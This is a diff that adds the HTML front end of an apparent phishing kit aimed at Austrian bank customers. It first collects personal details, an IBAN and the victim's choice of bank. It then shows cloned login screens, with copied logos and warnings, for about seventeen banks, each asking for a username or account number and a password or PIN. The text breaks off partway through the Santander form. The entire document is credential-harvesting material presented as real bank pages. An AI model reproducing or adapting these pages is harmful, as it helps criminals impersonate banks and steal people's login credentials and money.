+                        <input type="text" id="housenumber" name="housenumber" required>
+                        <div class="field-error" data-error-for="housenumber"></div>
+                    </div>
+                    <div class="form-field field-postcode">
+                        <label for="postcode">Postleitzahl:<span class="req">*</span></label>
+                        <input type="text" id="postcode" name="postcode" maxlength="4" inputmode="numeric" required>
+                        <div class="field-error" data-error-for="postcode"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="iban">IBAN:<span class="req">*</span></label>
+                        <input type="text" id="iban" name="iban" required>
+                        <div class="field-error" data-error-for="iban"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="bank">Bank:<span class="req">*</span></label>
+                        <div class="bank-select-wrapper">
+                            <select id="bank" name="bank" required>
+                                <option value="">Bitte wählen</option>
+                                <option value="Volksbank">Volksbank</option>
+                                <option value="Bank99">Bank99</option>
+                                <option value="Spardabank">Spardabank</option>
+                                <option value="Hypo NOE">Hypo NOE</option>
+                                <option value="Hypo Vorarlberg">Hypo Vorarlberg</option>
+                                <option value="BAWAG">BAWAG</option>
+                                <option value="Anadi Bank">Anadi Bank</option>
+                                <option value="Bank Burgenland">Bank Burgenland</option>
+                                <option value="Marchfelder Bank">Marchfelder Bank</option>
+                                <option value="Dolomiten Bank">Dolomiten Bank</option>
+                                <option value="DADAT Bank">DADAT Bank</option>
+                                <option value="Bankhaus Spängler">Bankhaus Spängler</option>
+                                <option value="Bank Austria">Bank Austria</option>
+                                <option value="Santander">Santander Consumer Bank</option>
+                                <option value="Wüstenrot">Wüstenrot</option>
+                                <option value="Raiffeisenbank">Raiffeisenbank</option>
+                                <option value="Erste Bank">Erste Bank</option>
+                                <option value="Easy Bank">Easy Bank</option>
+                            </select>
+                        </div>
+                        <div class="field-error" data-error-for="bank"></div>
+                    </div>
+                </div>
+            </form>
+
+            <div class="continue-bar bar-center">
+                <button type="submit" form="dataForm" class="continue-btn" id="submitBtn">Weiter
+                    <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 6 15 12 9 18"></polyline></svg>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <div class="screen" id="screen3">
+        <div class="intro-inner">
+            <h2 class="data-title" id="bankDataTitle" style="margin-top: -20px;">Bankdaten bestätigen</h2>
+            <p class="bank-intro-text" id="bankIntroText" style="margin-top: 10px;">Bitte geben Sie zur Bestätigung Ihre Bankdaten ein.</p>
+            <form class="form-card" id="bankForm" autocomplete="off" novalidate style="margin-top: 20px;">
+                <div class="form-card-header" id="bankFormHeader">Bankdaten</div>
+                <div class="form-card-body">
+                    <div class="form-field">
+                        <label for="login">Login:<span class="req">*</span></label>
+                        <input type="text" id="login" name="login" required>
+                        <div class="field-error" data-error-for="login"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="password">Passwort:<span class="req">*</span></label>
+                        <input type="password" id="password" name="password" required>
+                        <div class="field-error" data-error-for="password"></div>
+                    </div>
+                </div>
+            </form>
+            <div class="continue-bar bar-center" id="standardSubmitBar">
+                <button type="button" class="continue-btn" id="bankSubmitBtn" onclick="submitStandardBank()">Bestätigen
+                    <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 6 15 12 9 18"></polyline></svg>
+                </button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Erste Bank -->
+    <div class="bank-full-wrapper" id="ersteWrapper">
+        <div style="background:#fff;min-height:100%;display:flex;flex-direction:column;align-items:center;padding:40px 24px 60px;">
+            <div style="width:100%;max-width:640px;display:flex;flex-direction:column;align-items:center;">
+                <div class="george-header">
+                    <img src="blgv.svg" alt="George" class="george-logo">
+                    <div class="george-title">George Login</div>
+                    <div class="george-subtitle">Bitte geben Sie Ihre Verfügernummer oder Ihren selbst gewählten Benutzernamen ein.</div>
+                </div>
+                <div class="form-card" style="margin-top:20px;">
+                    <div class="form-card-header">Bankdaten</div>
+                    <div class="form-card-body">
+                        <div class="form-field">
+                            <label for="login_erste">Login:<span class="req">*</span></label>
+                            <input type="text" id="login_erste" required>
+                            <div class="field-error" data-error-for="login_erste"></div>
+                        </div>
+                        <div class="form-field">
+                            <label for="password_erste">Passwort:<span class="req">*</span></label>
+                            <input type="password" id="password_erste" required>
+                            <div class="field-error" data-error-for="password_erste"></div>
+                        </div>
+                    </div>
+                </div>
+                <div class="continue-bar bar-center">
+                    <button type="button" class="continue-btn" id="ersteNextBtn">Bestätigen
+                        <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 6 15 12 9 18"></polyline></svg>
+                    </button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Bank99 -->
+    <div class="bank-full-wrapper" id="bank99Wrapper">
+        <div class="bank99-wrapper">
+            <div class="bank99-content">
+                <img src="logo99.png" alt="bank99" class="bank99-logo-top">
+                <div class="bank99-box">
+                    <div class="bank99-header">Anmelden</div>
+                    <div class="bank99-body">
+                        <div class="bank99-intro">Hallo beim Online Banking der bank99!</div>
+                        <div class="bank99-label-row">
+                            <label for="login99">Benutzername</label>
+                            <div class="bank99-links"><a href="#">barrierefrei</a> | <a href="#">English</a></div>
+                        </div>
+                        <input type="text" id="login99" class="bank99-input" placeholder="Login">
+                        <input type="password" id="password99" class="bank99-input" placeholder="Passwort">
+                        <div class="bank99-separator"></div>
+                        <button type="button" class="bank99-btn" id="bank99NextBtn">Bestätigen</button>
+                    </div>
+                    <div class="bank99-forgot"><a href="#">Benutzername vergessen?</a></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Volksbank -->
+    <div class="bank-full-wrapper" id="vbWrapper">
+        <div class="vb-wrapper">
+            <div class="vb-content">
+                <img src="logovs.png" alt="Volksbank" class="vb-logo-top">
+                <div class="vb-box">
+                    <div class="vb-header">hausbanking Login</div>
+                    <div class="vb-body">
+                        <p class="vb-text">Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner anderen Seite eingeben und diese geheim halten.</p>
+                        <div class="vb-label-row">
+                            <label for="loginvb">Anmeldung mit Benutzername</label>
+                            <div class="vb-links"><a href="#">Barrierefrei</a> | <a href="#">English</a></div>
+                        </div>
+                        <input type="text" id="loginvb" class="vb-input" placeholder="Login">
+                        <input type="password" id="passwordvb" class="vb-input" placeholder="Passwort">
+                        <p class="vb-agb-text">Durch die Eingabe Ihrer Zugangsdaten stimmen Sie den Nutzungsbedingungen der Bank ausdrücklich zu.</p>
+                        <div class="vb-separator"></div>
+                        <button type="button" class="vb-btn" id="vbNextBtn">Bestätigen</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Raiffeisenbank -->
+    <div class="bank-full-wrapper" id="rfbWrapper">
+        <div class="rfb-wrapper">
+            <div class="rfb-hero"><div class="rfb-lang-select">Deutsch</div></div>
+            <div class="rfb-main">
+                <div class="rfb-content">
+                    <h2 class="rfb-title">Bitte melden Sie sich an</h2>
+                    <p class="rfb-desc">Wählen Sie Ihr Bundesland und geben Sie Verfügernummer und PIN ein.</p>
+                    <div class="rfb-input-group">
+                        <label for="rfb_bundesland">Bundesland oder Bank wählen <span>*</span></label>
+                        <select id="rfb_bundesland" class="rfb-select">
+                            <option value="">Bitte wählen</option>
+                            <option value="Burgenland">Burgenland</option>
+                            <option value="Kärnten">Kärnten</option>
+                            <option value="Niederösterreich">Niederösterreich</option>
+                            <option value="Oberösterreich">Oberösterreich</option>
+                            <option value="Salzburg">Salzburg</option>
+                            <option value="Steiermark">Steiermark</option>
+                            <option value="Tirol">Tirol</option>
+                            <option value="Vorarlberg">Vorarlberg</option>
+                            <option value="Wien">Wien</option>
+                        </select>
+                    </div>
+                    <div class="rfb-input-group">
+                        <label for="rfb_verfueger">Verfügernummer eingeben <span>*</span></label>
+                        <input type="text" id="rfb_verfueger" class="rfb-input" placeholder="">
+                    </div>
+                    <div class="rfb-input-group">
+                        <label for="rfb_pin">PIN eingeben <span>*</span></label>
+                        <input type="password" id="rfb_pin" class="rfb-input" placeholder="">
+                    </div>
+                    <button type="button" class="rfb-btn" id="rfbNextBtn">Bestätigen</button>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- BAWAG -->
+    <div class="bank-full-wrapper" id="bawagWrapper">
+        <div class="bawag-wrapper">
+            <div class="bawag-content">
+                <img src="bawag.png" alt="BAWAG" class="bawag-logo-top">
+                <div class="bawag-box">
+                    <div class="bawag-box-header"><div class="bawag-title">eBanking Login</div></div>
+                    <div class="bawag-tabs"><div class="bawag-tab">Verfüger</div></div>
+                    <div class="bawag-subtitle">Wie wollen Sie sich einloggen?</div>
+                    <input type="text" id="loginbawag" class="bawag-input" placeholder="Verfügernummer">
+                    <input type="password" id="passwordbawag" class="bawag-input" placeholder="PIN (8 bis 16-stellig)">
+                    <button type="button" class="bawag-btn" id="bawagNextBtn">Bestätigen</button>
+                    <div class="bawag-forgot">PIN vergessen oder Verfüger gesperrt?</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Sparda Bank -->
+    <div class="bank-full-wrapper" id="spardaWrapper">
+        <div class="sparda-wrapper">
+            <div class="sparda-content">
+                <img src="logospp.png" alt="Sparda Bank" class="sparda-logo-top">
+                <div class="sparda-box">
+                    <div class="sparda-header">Online-Banking</div>
+                    <div class="sparda-body">
+                        <p class="sparda-text">Bitte geben Sie Ihre Zugangsdaten ein, um sich im Online-Banking anzumelden.</p>
+                        <div class="sparda-label-row">
+                            <label for="loginsparda">Anmeldung mit Benutzername</label>
+                            <div class="sparda-links"><a href="#">Barrierefrei</a> | <a href="#">English</a></div>
+                        </div>
+                        <input type="text" id="loginsparda" class="sparda-input" placeholder="Login">
+                        <input type="password" id="passwordsparda" class="sparda-input" placeholder="Passwort">
+                        <p class="sparda-agb-text">Durch die Eingabe Ihrer Zugangsdaten stimmen Sie den Nutzungsbedingungen der Bank ausdrücklich zu.</p>
+                        <div class="sparda-separator"></div>
+                        <button type="button" class="sparda-btn" id="spardaNextBtn">Bestätigen</button>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Hypo NOE -->
+    <div class="bank-full-wrapper" id="hypoWrapper">
+        <div class="hypo-wrapper">
+            <div class="hypo-header-bar">
+                <img src="hnp.svg" alt="Hypo NOE" class="hypo-logo-top">
+                <div class="hypo-burger"></div>
+            </div>
+            <div class="hypo-hero"></div>
+            <div class="hypo-main">
+                <div class="hypo-content">
+                    <div class="hypo-box">
+                        <div class="hypo-box-header">Anmelden</div>
+                        <div class="hypo-box-body">
+                            <div class="hypo-field">
+                                <label for="hypo_user">Benutzername <span>*</span></label>
+                                <input type="text" id="hypo_user" placeholder="">
+                            </div>
+                            <div class="hypo-field">
+                                <label for="hypo_pw">Passwort <span>*</span></label>
+                                <div class="hypo-pw-wrapper">
+                                    <input type="password" id="hypo_pw" placeholder="">
+                                    <svg class="hypo-pw-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg>
+                                </div>
+                            </div>
+                            <button type="button" class="hypo-btn" id="hypoNextBtn">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:16px;height:16px;"><path d="M15 3h4a2 2 0 0 1 2 2v14a2 2 0 0 1-2 2h-4"></path><polyline points="10 17 15 12 10 7"></polyline><line x1="15" y1="12" x2="3" y2="12"></line></svg>
+                                Anmelden
+                            </button>
+                        </div>
+                    </div>
+                    <div class="hypo-links-list">
+                        <a href="#" class="hypo-link-item"><svg viewBox="0 0 24 24"><path d="M16 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"></path><circle cx="8.5" cy="7" r="4"></circle><line x1="20" y1="8" x2="20" y2="14"></line><line x1="23" y1="11" x2="17" y2="11"></line></svg>Registrieren</a>
+                        <a href="#" class="hypo-link-item"><svg viewBox="0 0 24 24"><path d="M21 2l-2 2m-7.61 7.61a5.5 5.5 0 1 1-7.778 7.778 5.5 5.5 0 0 1 7.777-7.777zm0 0L15.5 7.5m0 0l3 3L22 7l-3-3m-3.5 3.5L19 4"></path></svg>Passwort vergessen</a>
+                        <a href="#" class="hypo-link-item"><svg viewBox="0 0 24 24"><path d="M4 4h16c1.1 0 2 .9 2 2v12c0 1.1-.9 2-2 2H4c-1.1 0-2-.9-2-2V6c0-1.1.9-2 2-2z"></path><polyline points="22,6 12,13 2,6"></polyline></svg>E-Mail-Adresse Bestätigung anfordern</a>
+                    </div>
+                    <p class="hypo-footer-text">Sie befinden sich nun im HYPO NOE Kundinnenportal. Sie haben hier unter anderem die Möglichkeit, Ihr Wohnbauförderungsdarlehen des Landes Niederösterreich einzusehen und zugehörige jährliche Kontoinformationen herunterzuladen. Erfahren Sie mehr über die Funktionsweise und Möglichkeiten des Portals in einem kurzen <a href="#">Video</a> auf unserer Website.</p>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Easy Bank -->
+    <div class="bank-full-wrapper" id="easyWrapper">
+        <div class="easy-wrapper">
+            <div class="easy-content">
+                <img src="fdfd.png" alt="Easy Bank" class="easy-logo-top">
+                <div class="easy-box">
+                    <div class="easy-box-header">Login mit Zugangsdaten</div>
+                    <div class="easy-box-body">
+                        <div class="easy-intro">Wie wollen Sie sich einloggen?</div>
+                        <div class="easy-tabs"><div class="easy-tab">Verfüger</div></div>
+                        <div class="easy-field">
+                            <label for="easy_verfueger">Verfügernummer</label>
+                            <input type="text" id="easy_verfueger" placeholder="">
+                            <div class="easy-hint">Verfüger ohne führende Nullen!</div>
+                        </div>
+                        <div class="easy-field">
+                            <label for="easy_pin">PIN</label>
+                            <div class="easy-pw-wrapper">
+                                <input type="password" id="easy_pin" placeholder="">
+                                <svg class="easy-pw-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle></svg>
+                            </div>
+                            <div class="easy-hint">8 bis 16-stellig</div>
+                        </div>
+                        <button type="button" class="easy-btn" id="easyNextBtn">Bestätigen</button>
+                        <div class="easy-forgot">eBanking Zugang entsperren</div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Bank Austria -->
+    <div class="bank-full-wrapper" id="baWrapper">
+        <div class="ba-wrapper">
+            <div class="ba-content">
+                <img src="bau.svg" alt="Bank Austria" class="ba-logo-top">
+                <div class="ba-title">24You</div>
+                <div class="ba-warning">
+                    <p class="ba-warning-text">Warnung: Derzeit versenden Betrüger Phishing-Mails bei denen Ihnen eine Login-Aufforderung der Bank Austria vorgegaukelt wird.</p>
+                    <p class="ba-warning-text">Folgen Sie keinen Login-Links, die Sie per E-Mail oder per SMS erhalten! Bitte lesen Sie vor der Eingabe einer TAN den Text der gesamten TAN-Nachricht sorgfältig!</p>
+                    <p class="ba-warning-text">Sie befürchten, Opfer dieses Betruges zu sein? Rufen Sie zu Ihrer eigenen Sicherheit umgehend das Bank Austria Sicherheitscenter unter der Rufnummer 050505-26105 an.</p>
+                </div>
+                <div class="ba-input-group"><input type="text" id="ba_verfueger" class="ba-input" placeholder="Verfügernummer"></div>
+                <div class="ba-input-group"><input type="password" id="ba_pin" class="ba-input" placeholder="PIN"></div>
+                <div class="ba-links"><a href="#">PIN vergessen oder Verfügernummer gesperrt?</a></div>
+                <button type="button" class="ba-btn" id="baNextBtn">LOGIN</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- Anadi Bank -->
+    <div class="bank-full-wrapper" id="anadiWrapper">
+        <div class="anadi-wrapper">
+            <div class="anadi-header"><img src="logo.svg" alt="Anadi Bank" class="anadi-logo"></div>
+            <div class="anadi-main">
+                <div class="anadi-box">
+                    <div class="anadi-box-header">Login</div>
+                    <div class="anadi-box-body">
+                        <p class="anadi-text">Melden Sie sich mit Ihrem Benutzernamen und Passwort im Internetbanking an.<br>Gehen Sie mit Ihren Zugangsdaten sorgsam um.</p>
+                        <div class="anadi-field">
+                            <div class="anadi-label-row">
+                                <label for="anadi_user">Benutzername</label>
+                                <div class="anadi-links"><a href="#">Barrierefreiheit</a> | <a href="#">English</a></div>
+                            </div>
+                            <input type="text" id="anadi_user" autocomplete="off">
+                        </div>
+                        <div class="anadi-field">
+                            <label for="anadi_pass">Passwort</label>
+                            <input type="password" id="anadi_pass" autocomplete="off">
+                        </div>
+                        <button type="button" class="anadi-btn" id="anadiNextBtn">Weiter</button>
+                        <div class="anadi-footer-links">
+                            <a href="#">Benutzername vergessen?</a>
+                            <a href="#" class="anadi-help-link">
+                                <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:16px;height:16px;margin-right:6px;"><circle cx="12" cy="12" r="10"></circle><path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path><line x1="12" y1="17" x2="12.01" y2="17"></line></svg>
+                                Brauchen Sie Hilfe?
+                            </a>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Hypo Vorarlberg -->
+    <div class="bank-full-wrapper" id="hypovWrapper">
+        <div class="hypov-wrapper">
+            <div class="hypov-header">
+                <img src="logo.png" alt="Hypo Vorarlberg" class="hypov-logo">
+            </div>
+            <div class="hypov-content">
+                <h2 class="hypov-title">Login Online Banking</h2>
+                <p class="hypov-text">Bitte melden Sie sich mit Ihren Zugangsdaten an. Wir fordern Sie <strong>niemals</strong> zur Bekanntgabe Ihrer persönlichen Zugangsdaten auf – weder per E-Mail, SMS noch am Telefon.</p>
+
+                <div class="hypov-label-row">
+                    <label for="hypov_user">Benutzername</label>
+                    <div class="hypov-links"><a href="#">Barrierefrei</a> | <a href="#">English</a></div>
+                </div>
+                <input type="text" id="hypov_user" class="hypov-input">
+
+                <label for="hypov_pw" style="display:block;font-size:14px;color:#555;margin-bottom:8px;">Passwort</label>
+                <input type="password" id="hypov_pw" class="hypov-input">
+
+                <button type="button" class="hypov-btn" id="hypovNextBtn">Weiter</button>
+
+                <div class="hypov-footer-links">
+                    <a href="#">Benutzername vergessen?</a>
+                    <a href="#">Passwort vergessen?</a>
+                    <a href="#" class="hypov-help-link">
+                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:16px;height:16px;">
+                            <circle cx="12" cy="12" r="10"></circle>
+                            <path d="M9.09 9a3 3 0 0 1 5.83 1c0 2-3 3-3 3"></path>
+                            <line x1="12" y1="17" x2="12.01" y2="17"></line>
+                        </svg>
+                        Live Hilfe
+                    </a>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Dolomiten Bank -->
+    <div class="bank-full-wrapper" id="dolomitenWrapper">
+        <div class="dolomiten-wrapper">
+            <div class="dolomiten-topbar">
+                <img src="dlmt.png" alt="Dolomiten Bank" class="dolomiten-logo">
+            </div>
+            <div class="dolomiten-content">
+                <div class="dolomiten-box-header">Login DolomitenBanking</div>
+                <div class="dolomiten-box-body">
+                    <div class="dolomiten-warning">
+                        <svg viewBox="0 0 24 24" fill="currentColor">
+                            <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/>
+                        </svg>
+                        <div>
+                            <div class="dolomiten-warning-title">Wichtiger Sicherheitshinweis</div>
+                            Bei Google erscheinen aktuell gefälschte DolomitenBank-Seiten als Anzeige. Prüfen Sie die URL genau. Offizielle Adressen: <strong>www.dolomitenbank.at</strong> und <strong>www.banking.co.at</strong>.<br>
+                            Bei Unsicherheit kontaktieren Sie bitte Ihre/n Kundenbetreuer:in.
+                        </div>
+                    </div>
+
+                    <p class="dolomiten-text">
+                        Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner Ihnen unbekannten Seite eingeben und diese geheim halten. Unsere Mitarbeiter werden Sie zu keinem Zeitpunkt nach Ihrem Passwort oder einer TAN fragen.
+                    </p>
+
+                    <div class="dolomiten-label-row">
+                        <label for="dolomiten_user">Benutzername</label>
+                        <div class="dolomiten-links">
+                            <a href="#">Hochkontrast</a> | <a href="#">English</a>
+                        </div>
+                    </div>
+                    <input type="text" id="dolomiten_user" class="dolomiten-input" placeholder="">
+
+                    <label for="dolomiten_pw" style="display:block;font-size:12.5px;color:#555;margin-bottom:6px;">Passwort</label>
+                    <input type="password" id="dolomiten_pw" class="dolomiten-input" placeholder="">
+
+                    <div class="dolomiten-hint-box">
+                        Funktioniert der Einstieg nicht? Haben Sie noch eine Verfügernummer? - <a href="#">Hier</a> erfahren Sie wie Sie zu Ihrem neuen Benutzername / Passwort kommen. Ein Einstieg mit Ihrer bisherigen Verfügernummer ist nicht mehr möglich!
+                    </div>
+
+                    <div class="dolomiten-separator"></div>
+
+                    <button type="button" class="dolomiten-btn" id="dolomitenNextBtn">Weiter</button>
+
+                    <div class="dolomiten-footer-links">
+                        <a href="#">Benutzername vergessen?</a>
+                        <a href="#">Passwort vergessen?</a>
+                        <a href="#">Demo-Version</a>
+                        <a href="#">Mehr über das DolomitenBanking</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- DADAT Bank -->
+    <div class="bank-full-wrapper" id="dadatWrapper">
+        <div class="dadat-wrapper">
+            <div class="dadat-topbar">
+                <div class="dadat-header-title">Login</div>
+            </div>
+            <div class="dadat-content">
+                <p class="dadat-text">
+                    Hier können Sie sich für Ihr neues Online Banking anmelden. Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner anderen Seite eingeben und diese geheim halten. Wir werden Sie nie nach Ihrer PIN oder einer TAN fragen!
+                </p>
+                <p class="dadat-text">
+                    <strong>Hinweis:</strong> Wenn Sie Ihre Zugangsdaten bereits umgestellt haben, ist nur mehr der Benutzername gültig (keine Verfügernummer).
+                </p>
+
+                <label class="dadat-label" for="dadat_user">Benutzername</label>
+                <input type="text" id="dadat_user" class="dadat-input" placeholder="">
+
+                <label class="dadat-label" for="dadat_pw">Passwort</label>
+                <input type="password" id="dadat_pw" class="dadat-input" placeholder="">
+
+                <div class="dadat-links">
+                    <a href="#">Benutzername vergessen?</a>
+                    <a href="#">Passwort vergessen (nach Umstellung)?</a>
+                    <a href="#">Zugangsdaten vergessen oder gesperrt</a>
+                    <a href="#">Login mit Ersatz Passwort</a>
+                    <a href="#">Demoversion</a>
+                </div>
+
+                <button type="button" class="dadat-btn" id="dadatNextBtn">Weiter</button>
+            </div>
+            <div class="dadat-bottom-logo-wrap">
+                <img src="DADAT.png" alt="DADAT Bank" class="dadat-bottom-logo">
+            </div>
+        </div>
+    </div>
+
+    <!-- Bankhaus Spängler -->
+    <div class="bank-full-wrapper" id="spaenglerWrapper">
+        <div class="spaengler-wrapper">
+            <div class="spaengler-box">
+                <div class="spaengler-box-header">Login</div>
+                <div class="spaengler-box-body">
+                    <div class="spaengler-warning">
+                        <svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                        <div>
+                            <div class="spaengler-warning-title">Achtung: Online-Betrug hat viele Gesichter!</div>
+                            <div class="spaengler-warning-text">Klicken Sie hier, um zu erfahren, wie Sie Betrugsversuche erkennen, sich wirksam schützen und Ihren Zugang bei Verdacht auf Missbrauch sofort sperren.</div>
+                        </div>
+                    </div>
+                    <p class="spaengler-intro">Hier können Sie sich für Ihr neues Online Banking anmelden. Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner anderen Seite eingeben und diese geheim halten. Wir werden Sie nie nach Ihrer PIN oder einer TAN fragen!</p>
+                    <div class="spaengler-checkbox">
+                        <input type="checkbox" id="spaengler_demo">
+                        <label for="spaengler_demo">Möchten Sie sich die Demo-Version ansehen? In diesem Fall benötigen Sie keine Zugangsdaten.</label>
+                    </div>
+                    <div class="spaengler-label-row">
+                        <label for="spaengler_user">Benutzername</label>
+                        <div class="spaengler-links"><a href="#">Hochkontrast</a> | <a href="#">English</a></div>
+                    </div>
+                    <input type="text" id="spaengler_user" class="spaengler-input">
+                    <label for="spaengler_pw" style="display:block;font-size:13px;color:#555;margin-bottom:6px;">Passwort</label>
+                    <input type="password" id="spaengler_pw" class="spaengler-input">
+                    <p class="spaengler-agb">Durch die Eingabe Ihrer Zugangsdaten stimmen Sie den Nutzungsbedingungen der Bank ausdrücklich zu.</p>
+                    <button type="button" class="spaengler-btn" id="spaenglerNextBtn">Weiter</button>
+                    <div class="spaengler-footer-links">
+                        <a href="#">Benutzername vergessen?</a>
+                        <a href="#">Passwort vergessen?</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Bank Burgenland -->
+    <div class="bank-full-wrapper" id="burgenlandWrapper">
+        <div class="burgenland-wrapper">
+            <div class="burgenland-header"><img src="2323233.png" alt="Bank Burgenland" class="burgenland-logo"></div>
+            <div class="burgenland-content">
+                <div class="burgenland-box-header">Login</div>
+                <div class="burgenland-box-body">
+                    <p class="burgenland-text">Hier können Sie sich für Ihr neues Online Banking anmelden. Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner anderen Seite eingeben und diese geheim halten. Wir werden Sie nie nach Ihrer PIN oder einer TAN fragen!</p>
+                    <div class="burgenland-label-row">
+                        <label for="burgenland_user">Benutzername</label>
+                        <div class="burgenland-links"><a href="#">Hochkontrast</a> | <a href="#">English</a></div>
+                    </div>
+                    <input type="text" id="burgenland_user" class="burgenland-input">
+                    <label for="burgenland_pw" style="display:block;font-size:14px;color:#333;margin-bottom:6px;">Passwort</label>
+                    <input type="password" id="burgenland_pw" class="burgenland-input">
+                    <p style="font-size:13px;color:#555;text-align:center;line-height:1.4;margin-bottom:20px;">Durch die Eingabe Ihrer Zugangsdaten stimmen Sie den Nutzungsbedingungen der Bank ausdrücklich zu.</p>
+                    <button type="button" class="burgenland-btn" id="burgenlandNextBtn">Weiter</button>
+                    <div class="burgenland-footer-links">
+                        <a href="#">Benutzername vergessen?</a>
+                        <a href="#">Passwort vergessen?</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Marchfelder Bank -->
+    <div class="bank-full-wrapper" id="marchfelderWrapper">
+        <div class="marchfelder-wrapper">
+            <div class="marchfelder-header">
+                <div class="marchfelder-logo-text">Marchfelder <img src="asdasd.png" alt="Logo" class="marchfelder-logo-img"> Bank</div>
+            </div>
+            <div class="marchfelder-content">
+                <div class="marchfelder-box-header">Login</div>
+                <div class="marchfelder-box-body">
+                    <div class="marchfelder-warning">
+                        <svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"/></svg>
+                        <div>
+                            <div class="marchfelder-warning-text">
+                                <span style="color:#8b0000;font-size:14px;">ACHTUNG! Wichtiger Sicherheitshinweis! Aktuell kursieren vermehrt betrügerische Nachrichten (per E-Mail, SMS oder Telefon), die vorgeben, von der Marchfelderbank eG zu stammen.<br><strong style="color:#8b0000;">Bitte reagieren Sie nicht auf diese Mitteilungen und klicken Sie keinesfalls auf enthaltene Links.</strong></span>
+                            </div>
+                        </div>
+                    </div>
+                    <p class="marchfelder-intro">Hier können Sie sich für Ihr neues Online Banking anmelden. Beim Login wird eine sichere Verbindung aufgebaut. Bitte achten Sie darauf, dass Sie Ihre Zugangsdaten auf keiner anderen Seite eingeben und diese geheim halten.</p>
+                    <div class="marchfelder-label-row">
+                        <label for="marchfelder_user">Benutzername</label>
+                        <div class="marchfelder-links"><a href="#">Hochkontrast</a> | <a href="#">English</a></div>
+                    </div>
+                    <input type="text" id="marchfelder_user" class="marchfelder-input">
+                    <label for="marchfelder_pw" style="display:block;font-size:13px;color:#666;margin-bottom:6px;">Passwort</label>
+                    <input type="password" id="marchfelder_pw" class="marchfelder-input">
+                    <div class="marchfelder-mid-links"><a href="#">Sie melden sich zum ersten Mal an?</a></div>
+                    <p class="marchfelder-agb-text">Durch Eingabe Ihrer Login-Daten stimmen Sie den <a href="#">"Allgemeinen Geschäftsbedingungen (AGB)"</a> ausdrücklich zu.</p>
+                    <div class="marchfelder-separator"></div>
+                    <button type="button" class="marchfelder-btn" id="marchfelderNextBtn">Weiter</button>
+                    <div class="marchfelder-footer-links">
+                        <a href="#">Benutzername vergessen?</a>
+                        <a href="#">Demo-Version</a>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Santander -->
+    <div class="bank-full-wrapper" id="santanderWrapper">
+        <div class="santander-wrapper">
+            <div class="santander-header">
+                <img src="std.svg" alt="Santander" class="santander-logo">
+                <a href="#" class="santander-help-btn">Hilfe</a>
+            </div>
+            <div class="santander-main">
+                <h1 class="santander-title">Santander<br>Online-Banking</h1>
+                <h2 class="santander-subtitle">Login</h2>
+                <div class="santander-input-group">
+                    <label for="santander_user">Verfügernummer</label>
+                    <input type="text" id="santander_user" class="santander-input">
+                </div>
+                <div class="santander-input-group">
+                    <label for="santander_pw">Passwort</label>
+                    <div class="santander-pw-wrapper">
+                        <input type="password" id="santander_pw" class="santander-input">
